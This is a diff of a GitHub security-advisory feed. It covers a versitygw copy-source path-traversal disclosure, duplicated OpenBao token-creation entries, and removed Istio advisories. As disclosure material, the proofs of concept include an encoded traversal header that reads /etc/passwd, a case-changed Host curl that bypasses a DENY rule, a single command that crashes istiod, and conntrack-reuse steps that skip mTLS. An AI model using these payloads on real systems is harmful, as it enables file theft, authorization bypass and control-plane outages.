+<pre><code class="language-go">// utils.ValidateCopySource("bucket/../../../../etc/passwd") returns an error
+// (object resolves to "../../../../etc/passwd" -&gt; IsObjectNameValid == false),
+// whereas the encoded variant "bucket/safe%3FversionId%3D..%2f..%2f..%2f..%2fsecret.txt"
+// is ACCEPTED because the validator only sees object == "safe".
+</code></pre>
+<h3 id="6-over-the-wire-equivalent">6. Over-the-wire equivalent</h3>
+<p>Against a live POSIX-backed gateway, the same primitive is a single signed request (the PoC exercises the exact functions this request reaches):</p>
+<pre><code>PUT /bucket/loot HTTP/1.1
+Host: gw.local
+Authorization: AWS4-HMAC-SHA256 Credential=&lt;attacker-access-key&gt;/.../s3/aws4_request, SignedHeaders=host;x-amz-content-sha256;x-amz-copy-source;x-amz-date, Signature=&lt;valid&gt;
+X-Amz-Copy-Source: bucket/safe%3FversionId%3D..%2f..%2f..%2f..%2fetc%2fpasswd
+X-Amz-Content-Sha256: UNSIGNED-PAYLOAD
+X-Amz-Date: &lt;date&gt;
+
+(empty body)
+</code></pre>
+<p>followed by <code>GET /bucket/loot</code> to retrieve the disclosed file. <code>X-Amz-Copy-Source</code> is a signed header, so the request is a fully valid SigV4 request from the attacker's own credentials; the traversal rides inside the legitimately-signed value.</p>
+<h2 id="remediation">Remediation</h2>
+<p>Use a single, canonical parse of <code>X-Amz-Copy-Source</code> for both authorization/validation and backend path construction, and re-apply the object-name traversal check to the <em>exact</em> key the backend will use. Concretely:</p>
+<ol>
+<li>Make <code>ValidateCopySource</code> and <code>backend.ParseCopySource</code> agree on decode/split order — split the <code>?versionId=</code> suffix on the <strong>same</strong> string (either both raw, or both decoded). Splitting on the raw header is the safer choice since <code>?</code> and <code>=</code> should not appear un-encoded in a real key; reject any object key that, once decoded, still contains a <code>?versionId=</code> token in an unexpected position.</li>
+<li>After parsing, validate the <strong>backend's</strong> <code>srcObject</code> (the decoded key actually joined onto the path) with <code>IsObjectNameValid</code>, not a separately-derived substring. Equivalently, have the controller pass the already-parsed <code>(srcBucket, srcObject, versionId)</code> tuple to the backend instead of re-parsing the raw header in two places.</li>
+<li>Defense in depth in the POSIX/ScoutFS backend: after <code>filepath.Join(srcBucket, srcObject)</code>, verify the cleaned result still has the <code>srcBucket</code> prefix (does not begin with <code>..</code> and is not absolute) before <code>os.Open</code>, and prefer <code>os.Root</code>/<code>openat</code>-style rooted opens (Go 1.24+ <code>os.Root</code>) so a traversing key cannot escape the gateway root even if validation is bypassed. Apply the same fix to <code>UploadPartCopy</code>.</li>
+</ol>
+<p>Please credit 5ud0 / Tarmo Technologies.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/versity/versitygw/security/advisories/GHSA-4j3m-92w4-89g3">https://github.com/versity/versitygw/security/advisories/GHSA-4j3m-92w4-89g3</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-64853">https://nvd.nist.gov/vuln/detail/CVE-2026-64853</a></li>
+<li><a href="https://github.com/versity/versitygw/commit/67aaa80d999f225724c90f8f9f562e4163075580">https://github.com/versity/versitygw/commit/67aaa80d999f225724c90f8f9f562e4163075580</a></li>
+<li><a href="https://github.com/versity/versitygw/releases/tag/v1.7.0">https://github.com/versity/versitygw/releases/tag/v1.7.0</a></li>
+<li><a href="https://github.com/advisories/GHSA-4j3m-92w4-89g3">https://github.com/advisories/GHSA-4j3m-92w4-89g3</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-4j3m-92w4-89g3</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-07T22:42:44.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[github.com/openbao/openbao/v2] OpenBao - Internal Operation Dispatching Leads to Token Creation]]></title>
+        <id>https://github.com/advisories/GHSA-rh46-vc3j-w2w3</id>
+        <link href="https://github.com/advisories/GHSA-rh46-vc3j-w2w3"/>
+        <updated>2026-12-07T20:15:07.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="impact">Impact</h3>
+<p>OpenBao's request handling mechanism did not validate operation type when non-HTTP API requests were created, such as with inline authentication and workflows. Certain internal operation types would result in token issues when handled as a login request. While these operations would by default not specify policies, identity entity resolution would still occur, potentially leading to attached policies on this token. All existing community-maintained plugins did not perform policy resolution on any internal operations and thus token scope would be limited.</p>
+<h3 id="patches">Patches</h3>
+<p>This has been patched in v2.6.2.</p>
+<h3 id="credits">Credits</h3>
+<p>Gia Bui (@yabeow) from Calif.io reported the inline auth problem and expanded impact was disclosed by @cipherboy.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/openbao/openbao/security/advisories/GHSA-rh46-vc3j-w2w3">https://github.com/openbao/openbao/security/advisories/GHSA-rh46-vc3j-w2w3</a></li>
+<li><a href="https://github.com/openbao/openbao/pull/3831">https://github.com/openbao/openbao/pull/3831</a></li>
+<li><a href="https://github.com/openbao/openbao/pull/3832">https://github.com/openbao/openbao/pull/3832</a></li>
+<li><a href="https://github.com/openbao/openbao/commit/1dd5a82ae1964bb95efc7e22d532d8516d639187">https://github.com/openbao/openbao/commit/1dd5a82ae1964bb95efc7e22d532d8516d639187</a></li>
+<li><a href="https://github.com/openbao/openbao/commit/5b2d1a7575183d35a5e2566ad2edd9fec799e5b5">https://github.com/openbao/openbao/commit/5b2d1a7575183d35a5e2566ad2edd9fec799e5b5</a></li>
+<li><a href="https://github.com/openbao/openbao/releases/tag/v2.6.2">https://github.com/openbao/openbao/releases/tag/v2.6.2</a></li>
+<li><a href="https://github.com/advisories/GHSA-rh46-vc3j-w2w3">https://github.com/advisories/GHSA-rh46-vc3j-w2w3</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-rh46-vc3j-w2w3</uri>
+        </author>
+        <category label="severity" term="CRITICAL"/>
+        <published>2026-12-07T20:15:04.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[github.com/openbao/openbao] OpenBao - Internal Operation Dispatching Leads to Token Creation]]></title>
+        <id>https://github.com/advisories/GHSA-rh46-vc3j-w2w3</id>
+        <link href="https://github.com/advisories/GHSA-rh46-vc3j-w2w3"/>
+        <updated>2026-12-07T20:15:07.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="impact">Impact</h3>
+<p>OpenBao's request handling mechanism did not validate operation type when non-HTTP API requests were created, such as with inline authentication and workflows. Certain internal operation types would result in token issues when handled as a login request. While these operations would by default not specify policies, identity entity resolution would still occur, potentially leading to attached policies on this token. All existing community-maintained plugins did not perform policy resolution on any internal operations and thus token scope would be limited.</p>
+<h3 id="patches">Patches</h3>
+<p>This has been patched in v2.6.2.</p>
+<h3 id="credits">Credits</h3>
+<p>Gia Bui (@yabeow) from Calif.io reported the inline auth problem and expanded impact was disclosed by @cipherboy.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/openbao/openbao/security/advisories/GHSA-rh46-vc3j-w2w3">https://github.com/openbao/openbao/security/advisories/GHSA-rh46-vc3j-w2w3</a></li>
+<li><a href="https://github.com/openbao/openbao/pull/3831">https://github.com/openbao/openbao/pull/3831</a></li>
+<li><a href="https://github.com/openbao/openbao/pull/3832">https://github.com/openbao/openbao/pull/3832</a></li>
+<li><a href="https://github.com/openbao/openbao/commit/1dd5a82ae1964bb95efc7e22d532d8516d639187">https://github.com/openbao/openbao/commit/1dd5a82ae1964bb95efc7e22d532d8516d639187</a></li>
+<li><a href="https://github.com/openbao/openbao/commit/5b2d1a7575183d35a5e2566ad2edd9fec799e5b5">https://github.com/openbao/openbao/commit/5b2d1a7575183d35a5e2566ad2edd9fec799e5b5</a></li>
+<li><a href="https://github.com/openbao/openbao/releases/tag/v2.6.2">https://github.com/openbao/openbao/releases/tag/v2.6.2</a></li>
+<li><a href="https://github.com/advisories/GHSA-rh46-vc3j-w2w3">https://github.com/advisories/GHSA-rh46-vc3j-w2w3</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-rh46-vc3j-w2w3</uri>
+        </author>
+        <category label="severity" term="CRITICAL"/>
+        <published>2026-12-07T20:15:04.000Z</published>
+    </entry>
     <entry>
         <title type="html"><![CDATA[[istio.io/istio] Istio: Workload identity impersonation via a mis-encoded SAN when using an external certificate signer]]></title>
         <id>https://github.com/advisories/GHSA-jjv7-h974-mjch</id>
@@ -708,412 +1689,5 @@ spec:
         </author>
         <category label="severity" term="MODERATE"/>
         <published>2026-12-04T21:29:02.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[istio.io/istio] Istio: AuthorizationPolicy ipBlocks, notIpBlocks and source.ip not enforced on waypoints and sidecar HBONE inbound]]></title>
-        <id>https://github.com/advisories/GHSA-9gqj-583v-mpqp</id>
-        <link href="https://github.com/advisories/GHSA-9gqj-583v-mpqp"/>
-        <updated>2026-12-04T22:12:02.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p><code>AuthorizationPolicy</code> <code>source.ipBlocks</code>, <code>source.notIpBlocks</code> and the <code>source.ip</code> condition on ambient waypoints, and on sidecars receiving HBONE traffic, match the Envoy internal listener address, not the client IP. <code>DENY</code> rules on <code>ipBlocks</code> fail open, <code>notIpBlocks</code> rules match every request. <code>CUSTOM</code> rules on <code>ipBlocks</code> skip the external authorizer.</p>
-<h3 id="details">Details</h3>
-<p><code>ipBlocks</code>, <code>notIpBlocks</code> and <code>source.ip</code> are translated to the RBAC <code>direct_remote_ip</code> principal (<a href="https://github.com/istio/istio/blob/1.31.3/pilot/pkg/security/authz/model/generator.go#L151-L157">generator.go</a>). Waypoints, and sidecars for HBONE inbound traffic, enforce policy on the <code>main_internal</code> internal listener, where the direct remote address is always <code>envoy://internal</code>. The <code>original_dst</code> listener filter only restores the remote address, so <code>remoteIpBlocks</code>/<code>notRemoteIpBlocks</code> and <code>remote.ip</code> (<code>remote_ip</code>) work but <code>ipBlocks</code>/<code>notIpBlocks</code>/<code>source.ip</code> never see the client IP. This applies to <code>ALLOW</code>, <code>DENY</code> and <code>CUSTOM</code> actions. HTTP and TCP traffic are both affected.</p>
-<p>Fixes are available in 1.31.4 and 1.30.8.</p>
-<p>Workaround: use <code>remoteIpBlocks</code>, <code>notRemoteIpBlocks</code> and <code>remote.ip</code> instead of <code>ipBlocks</code>, <code>notIpBlocks</code> and <code>source.ip</code> in policies that apply to waypoints or to sidecars receiving HBONE traffic.</p>
-<h3 id="proof-of-concept">Proof of concept</h3>
-<p>Ambient namespace with a client pod and a waypoint, then a <code>DENY</code> on the client pod IP:</p>
-<pre><code class="language-yaml">apiVersion: security.istio.io/v1
-kind: AuthorizationPolicy
-metadata: {name: deny-test, namespace: amb}
-spec:
-  targetRefs: [{kind: Gateway, group: gateway.networking.k8s.io, name: waypoint}]
-  action: DENY
-  rules: [{from: [{source: {ipBlocks: ["&lt;client-pod-ip&gt;/32"]}}]}]
-</code></pre>
-<p>Requests from the client through the waypoint are still allowed. Same policy with <code>remoteIpBlocks</code> denies them. <code>notIpBlocks: ["&lt;client-pod-ip&gt;/32"]</code> denies the client. Full steps in <a href="https://github.com/istio/istio/issues/62522">https://github.com/istio/istio/issues/62522</a>.</p>
-<h3 id="impact">Impact</h3>
-<p>Authorization bypass. Users relying on <code>ipBlocks</code> or <code>source.ip</code> in <code>DENY</code>, <code>ALLOW</code> or <code>CUSTOM</code> policies on waypoints, or on sidecars receiving HBONE traffic from ambient workloads, to restrict clients get no enforcement from those rules, and <code>notIpBlocks</code> rules can deny legitimate traffic. Gateways are not affected in any release. Sidecars are only affected for HBONE traffic.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/istio/istio/security/advisories/GHSA-9gqj-583v-mpqp">https://github.com/istio/istio/security/advisories/GHSA-9gqj-583v-mpqp</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-145239">https://nvd.nist.gov/vuln/detail/CVE-2026-145239</a></li>
-<li><a href="https://github.com/istio/istio/issues/62522">https://github.com/istio/istio/issues/62522</a></li>
-<li><a href="https://github.com/istio/istio/pull/62558">https://github.com/istio/istio/pull/62558</a></li>
-<li><a href="https://github.com/istio/istio/pull/62636">https://github.com/istio/istio/pull/62636</a></li>
-<li><a href="https://github.com/istio/istio/pull/62644">https://github.com/istio/istio/pull/62644</a></li>
-<li><a href="https://github.com/istio/istio/pull/62645">https://github.com/istio/istio/pull/62645</a></li>
-<li><a href="https://github.com/istio/istio/commit/6a20e06275da959a4d06ffbcc8260e5891d0143c">https://github.com/istio/istio/commit/6a20e06275da959a4d06ffbcc8260e5891d0143c</a></li>
-<li><a href="https://github.com/istio/istio/commit/9dbea67dd920f0d52ae3d1acb865c750375086bb">https://github.com/istio/istio/commit/9dbea67dd920f0d52ae3d1acb865c750375086bb</a></li>
-<li><a href="https://github.com/istio/istio/commit/d06f9cb29e319153d6806474405032bbbfd99561">https://github.com/istio/istio/commit/d06f9cb29e319153d6806474405032bbbfd99561</a></li>
-<li><a href="https://github.com/istio/istio/commit/d9fa8b0cb2f652579659bde1ebcf7b3bdf013471">https://github.com/istio/istio/commit/d9fa8b0cb2f652579659bde1ebcf7b3bdf013471</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.30.8">https://github.com/istio/istio/releases/tag/1.30.8</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.31.4">https://github.com/istio/istio/releases/tag/1.31.4</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.32.0">https://github.com/istio/istio/releases/tag/1.32.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-9gqj-583v-mpqp">https://github.com/advisories/GHSA-9gqj-583v-mpqp</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-9gqj-583v-mpqp</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-04T22:11:59.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[istio.io/istio] Istio: AuthorizationPolicy conditions on request.headers[:authority] are bypassed by changing the host case]]></title>
-        <id>https://github.com/advisories/GHSA-7m6f-j3gp-2r53</id>
-        <link href="https://github.com/advisories/GHSA-7m6f-j3gp-2r53"/>
-        <updated>2026-12-04T22:11:33.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>An AuthorizationPolicy <code>when</code> condition on <code>request.headers[:authority]</code> (or <code>request.headers[host]</code>) is matched case-sensitively, so a request with a differently-cased host bypasses it.</p>
-<h3 id="details">Details</h3>
-<p><code>to.operation.hosts</code> has been matched case-insensitively since CVE-2021-39155, and GHSA-w44g-8m76-8gc5 did the same for methods. A <code>when</code> condition with <code>key: request.headers[:authority]</code> still goes through the generic header matcher and compiles to a case-sensitive Envoy <code>:authority</code> matcher. Envoy routes hosts case-insensitively, so a request for <code>ADMIN.example.com</code> reaches the <code>admin.example.com</code> route but does not match a DENY rule on <code>request.headers[:authority]</code>, or does match an ALLOW rule with <code>notValues</code>. <code>request.headers[host]</code> has the same issue, because Envoy maps the <code>host</code> header to <code>:authority</code>. HTTP/1.1 and HTTP/2 are both affected.</p>
-<h3 id="patches">Patches</h3>
-<p>Fixes are available in 1.30.8 and 1.31.4</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>Use <code>to.operation.hosts</code> / <code>notHosts</code> instead of <code>when</code> conditions on <code>request.headers[:authority]</code> or <code>request.headers[host]</code>.</p>
-<h3 id="proof-of-concept">Proof of concept</h3>
-<ol>
-<li><p>Route <code>admin.example.com</code> through an ingress gateway to a backend.</p>
-</li>
-<li><p>Apply on the gateway:</p>
-<pre><code class="language-yaml">apiVersion: security.istio.io/v1
-kind: AuthorizationPolicy
-metadata:
-  name: deny-admin
-  namespace: istio-system
-spec:
-  selector:
-    matchLabels:
-      istio: ingressgateway
-  action: DENY
-  rules:
-  - when:
-    - key: request.headers[:authority]
-      values: ["admin.example.com"]
-</code></pre>
-</li>
-<li><p><code>curl -H 'Host: admin.example.com' http://$GW/</code> returns 403; <code>curl -H 'Host: ADMIN.example.com' http://$GW/</code> reaches the backend.</p>
-</li>
-</ol>
-<h3 id="impact">Impact</h3>
-<p>Authorization bypass. A client can reach a host that an AuthorizationPolicy is meant to deny by changing the case of the Host / :authority header. Only policies using <code>when</code> conditions on <code>request.headers[:authority]</code> or <code>request.headers[host]</code> are affected; <code>to.operation.hosts</code> is not.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/istio/istio/security/advisories/GHSA-7m6f-j3gp-2r53">https://github.com/istio/istio/security/advisories/GHSA-7m6f-j3gp-2r53</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-145236">https://nvd.nist.gov/vuln/detail/CVE-2026-145236</a></li>
-<li><a href="https://github.com/istio/istio/commit/159ac99d3291f0e30f72464ec7138af3ffd0dcd9">https://github.com/istio/istio/commit/159ac99d3291f0e30f72464ec7138af3ffd0dcd9</a></li>
-<li><a href="https://github.com/istio/istio/commit/4f9c89717ca86bd65f8904f0800589500fde0c6d">https://github.com/istio/istio/commit/4f9c89717ca86bd65f8904f0800589500fde0c6d</a></li>
-<li><a href="https://github.com/istio/istio/commit/56134aab6a8e7836a209ed813ec09376f31edcdd">https://github.com/istio/istio/commit/56134aab6a8e7836a209ed813ec09376f31edcdd</a></li>
-<li><a href="https://github.com/istio/istio/commit/86660fdfa037ccadcc9341299e5d66574ec3eec7">https://github.com/istio/istio/commit/86660fdfa037ccadcc9341299e5d66574ec3eec7</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.30.8">https://github.com/istio/istio/releases/tag/1.30.8</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.31.4">https://github.com/istio/istio/releases/tag/1.31.4</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.32.0">https://github.com/istio/istio/releases/tag/1.32.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-7m6f-j3gp-2r53">https://github.com/advisories/GHSA-7m6f-j3gp-2r53</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-7m6f-j3gp-2r53</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-04T22:11:32.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[istio.io/istio] Istio: Sidecar TPROXY mode: mTLS/AuthorizationPolicy bypass via stale conntrack entry]]></title>
-        <id>https://github.com/advisories/GHSA-cxwg-46mx-q8hf</id>
-        <link href="https://github.com/advisories/GHSA-cxwg-46mx-q8hf"/>
-        <updated>2026-12-04T22:10:43.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>Istio TPROXY mode: mTLS/AuthorizationPolicy bypass via conntrack ESTABLISHED fast path on ephemeral port reuse</p>
-<h3 id="details">Details</h3>
-<p>In Istio sidecars using TPROXY interception mode, the inbound iptables chain &nbsp;ISTIO_INBOUND&nbsp; contains the rule &nbsp;-p tcp -m conntrack --ctstate RELATED,ESTABLISHED -j ISTIO_DIVERT&nbsp;, which marks and accepts the packet without redirecting it to Envoy on port 15006. Netfilter keeps the ESTABLISHED state for the whole lifetime of a conntrack entry. That includes closed connections, which persist for &nbsp;nf_conntrack_tcp_timeout_close&nbsp; (default 10s). If a client reuses the same source IP and port for a new connection to the same destination within that window, the new SYN matches the stale entry and bypasses Envoy. The traffic reaches the application's listening socket directly as plaintext, without PeerAuthentication STRICT mTLS enforcement or AuthorizationPolicy evaluation. Clients with small fixed connection pools or reconnect storms can trigger this under normal churn.</p>
-<p>Fixes are available in 1.31.4 and 1.30.8.</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>Use the default <code>REDIRECT</code> inbound interception mode instead of <code>TPROXY</code> (set the <code>sidecar.istio.io/interceptionMode: REDIRECT</code> pod annotation, or the mesh-wide <code>interceptionMode</code> default). Note that <code>REDIRECT</code> does not preserve the original client source IP.</p>
-<h3 id="proof-of-concept">Proof of Concept</h3>
-<p><strong>Prerequisites:</strong> a sidecar using TPROXY inbound interception (<code>ISTIO_INTERCEPTION_MODE=TPROXY</code>, iptables or nftables), mesh-wide PeerAuthentication <code>STRICT</code>, and an application listening behind the sidecar (e.g. Redis).</p>
-<p><strong>Steps:</strong></p>
-<ol>
-<li>From a client, connect to the application port and send non-TLS data. Envoy resets the connection (RST), which leaves a conntrack entry in <code>CLOSE</code> state. By default it persists for up to 10s (<code>nf_conntrack_tcp_timeout_close</code>):<pre><code class="language-bash">conntrack -L | grep &lt;client_ip&gt;:&lt;port&gt;
-</code></pre>
-</li>
-<li>Before the entry expires, open a new connection from the same source IP and port to the same destination. Binding the client socket to the same local port (<code>SO_REUSEADDR</code>/<code>SO_REUSEPORT</code>) forces this deterministically.</li>
-<li>The new SYN matches the stale <code>ESTABLISHED</code> entry. It hits the <code>ISTIO_DIVERT</code> rule and goes straight to the application, skipping Envoy on port 15006.</li>
-<li>Send plaintext over the new connection. The application accepts it, <code>tcpdump</code> shows unencrypted bytes, and Envoy's access log has no entry. Neither mTLS nor AuthorizationPolicy was evaluated.</li>
-</ol>
-<p><strong>Expected:</strong> every new SYN is redirected to Envoy (port 15006), so policy is always enforced.
-<strong>Observed:</strong> a SYN matching a stale conntrack entry bypasses Envoy.</p>
-<h3 id="impact">Impact</h3>
-<p>In TPROXY mode, a new connection reusing the 4-tuple of a recently closed connection bypasses Envoy. This defeats:</p>
-<ul>
-<li>mTLS enforcement, even with mesh-wide <code>PeerAuthentication: STRICT</code></li>
-<li>AuthorizationPolicy evaluation, so requests that should be denied reach the workload</li>
-</ul>
-<p>Clients with small fixed connection pools or reconnect storms can hit this during normal churn. Deployments using the default REDIRECT mode are not affected.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/istio/istio/security/advisories/GHSA-cxwg-46mx-q8hf">https://github.com/istio/istio/security/advisories/GHSA-cxwg-46mx-q8hf</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-145240">https://nvd.nist.gov/vuln/detail/CVE-2026-145240</a></li>
-<li><a href="https://github.com/istio/istio/commit/2c421b93f73e4c4dad2257ef012b0eb8096ec3cd">https://github.com/istio/istio/commit/2c421b93f73e4c4dad2257ef012b0eb8096ec3cd</a></li>
-<li><a href="https://github.com/istio/istio/commit/84087332129a734b612f6ef5ec916eeeb02c6715">https://github.com/istio/istio/commit/84087332129a734b612f6ef5ec916eeeb02c6715</a></li>
-<li><a href="https://github.com/istio/istio/commit/dd6f272a9f0d5cbfe6edd36365def9d0f2bba5ed">https://github.com/istio/istio/commit/dd6f272a9f0d5cbfe6edd36365def9d0f2bba5ed</a></li>
-<li><a href="https://github.com/istio/istio/commit/e0882256f1841ebe6567c15cc74504e41384605b">https://github.com/istio/istio/commit/e0882256f1841ebe6567c15cc74504e41384605b</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.30.8">https://github.com/istio/istio/releases/tag/1.30.8</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.31.4">https://github.com/istio/istio/releases/tag/1.31.4</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.32.0">https://github.com/istio/istio/releases/tag/1.32.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-cxwg-46mx-q8hf">https://github.com/advisories/GHSA-cxwg-46mx-q8hf</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-cxwg-46mx-q8hf</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-04T22:10:42.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[istio.io/istio] Istio: istiod crash (DoS) via istio.io/debug XDS request with a malformed resource name]]></title>
-        <id>https://github.com/advisories/GHSA-635j-qv98-9275</id>
-        <link href="https://github.com/advisories/GHSA-635j-qv98-9275"/>
-        <updated>2026-12-04T22:09:54.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>Any workload with a mesh identity can crash istiod with a single <code>istio.io/debug</code> XDS request whose resource name fails URL parsing, and istiod crash-loops while the request is repeated.</p>
-<h3 id="details">Details</h3>
-<p>istiod serves debug information over XDS on port 15012 (type <code>istio.io/debug</code>, used by <code>istioctl x internal-debug</code>). In <code>parseAndValidateDebugRequest</code> (pilot/pkg/xds/debuggen.go) the resource name is passed to <code>url.Parse</code> and the error is ignored, so a name that fails to parse (for example <code>%zz</code>, <code>http://[::1</code>, or one containing a control character) leaves the parsed URL nil and the next field access panics. The panic is not recovered on the XDS stream and the istiod process exits. The crash happens before the namespace allowlist check, so the caller only needs a valid mesh identity: a workload certificate or a service account token with audience <code>istio-ca</code>, which any user who can create a pod can obtain.</p>
-<h3 id="patches">Patches</h3>
-<p>Fixes are available in 1.30.8 and 1.31.4</p>
-<p>Workarounds: none in configuration. Restrict who can create pods and service account tokens; restarting istiod recovers it until the request is repeated.</p>
-<h3 id="proof-of-concept">Proof of concept</h3>
-<ol>
-<li><p>Install Istio (default or minimal profile).</p>
-</li>
-<li><p>From a context with a mesh identity, run:</p>
-<pre><code class="language-sh">istioctl x internal-debug '%zz'
-</code></pre>
-</li>
-<li><p>istiod panics with a nil pointer dereference and restarts. Repeating the request keeps it in CrashLoopBackOff.</p>
-</li>
-</ol>
-<h3 id="impact">Impact</h3>
-<p>Denial of service against the istiod control plane for the whole mesh: no config or endpoint updates, no certificates for new workloads, and failing admission webhooks. If the outage lasts beyond the workload certificate lifetime, mTLS between workloads starts to fail. Any user who can create a pod in any namespace can trigger it on a default install.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/istio/istio/security/advisories/GHSA-635j-qv98-9275">https://github.com/istio/istio/security/advisories/GHSA-635j-qv98-9275</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-145238">https://nvd.nist.gov/vuln/detail/CVE-2026-145238</a></li>
-<li><a href="https://github.com/istio/istio/commit/01210af6e0ce7b59abed5a5423a9956d76cd8544">https://github.com/istio/istio/commit/01210af6e0ce7b59abed5a5423a9956d76cd8544</a></li>
-<li><a href="https://github.com/istio/istio/commit/1c37c1e13cf2b7d9b47cfd3cbe76fced2ec9d411">https://github.com/istio/istio/commit/1c37c1e13cf2b7d9b47cfd3cbe76fced2ec9d411</a></li>
-<li><a href="https://github.com/istio/istio/commit/90e57800ee6c5d653f2d87db960492b76b72e7da">https://github.com/istio/istio/commit/90e57800ee6c5d653f2d87db960492b76b72e7da</a></li>
-<li><a href="https://github.com/istio/istio/commit/a079f649cbcb984cd8d9330699e165b89ff1f6a1">https://github.com/istio/istio/commit/a079f649cbcb984cd8d9330699e165b89ff1f6a1</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.30.8">https://github.com/istio/istio/releases/tag/1.30.8</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.31.4">https://github.com/istio/istio/releases/tag/1.31.4</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.32.0">https://github.com/istio/istio/releases/tag/1.32.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-635j-qv98-9275">https://github.com/advisories/GHSA-635j-qv98-9275</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-635j-qv98-9275</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-04T22:09:53.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[istio.io/istio] Istio: Ambient mode mTLS bypass via PeerAuthentication bug]]></title>
-        <id>https://github.com/advisories/GHSA-rr2c-p22p-6r9r</id>
-        <link href="https://github.com/advisories/GHSA-rr2c-p22p-6r9r"/>
-        <updated>2026-12-04T22:07:10.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>A boolean operator-precedence bug in <code>convertPeerAuthentication()</code> (<code>pilot/pkg/serviceregistry/ambient/authorization.go</code>) makes Istio ambient mode silently drop per-port STRICT mTLS enforcement. The mesh-level check is missing the "workload-level policy is unset" guard, so the port is wrongly treated as already covered by the mesh-wide STRICT policy.</p>
-<h3 id="details">Details</h3>
-<p>A boolean operator-precedence error in <code>convertPeerAuthentication()</code>&nbsp; (&nbsp;<code>pilot/pkg/serviceregistry/ambient/authorization.go</code>&nbsp;) causes Istio ambient mode to silently skip enforcement of a portLevelMtls&nbsp; STRICT setting.</p>
-<p>When a workload-level <code>PeerAuthentication</code> has mode <code>PERMISSIVE</code> or <code>DISABLE</code>, it can also set <code>portLevelMtls</code> to <code>STRICT</code> on a specific port. If the namespace has no <code>STRICT</code> <code>PeerAuthentication</code> and the mesh-wide (root namespace) <code>PeerAuthentication</code> is <code>STRICT</code>, the port is wrongly treated as already enforced by the parent policy. The "workload-level policy is unset" guard applies only to the namespace-level check. The mesh-level check is evaluated without it.</p>
-<p>As a result, the per-port <code>DENY</code> policy is not generated and not sent to ztunnel. The workload still references it by name, which leaves a dangling reference. ztunnel then accepts plaintext connections on a port the operator configured to require mTLS. Sidecar mode enforces <code>STRICT</code> correctly in the same configuration, so this is an ambient-only divergence. There is no error or warning.</p>
-<p>Fixes are available in 1.31.4 and 1.30.8.</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>Until you can upgrade, use one of these:</p>
-<ul>
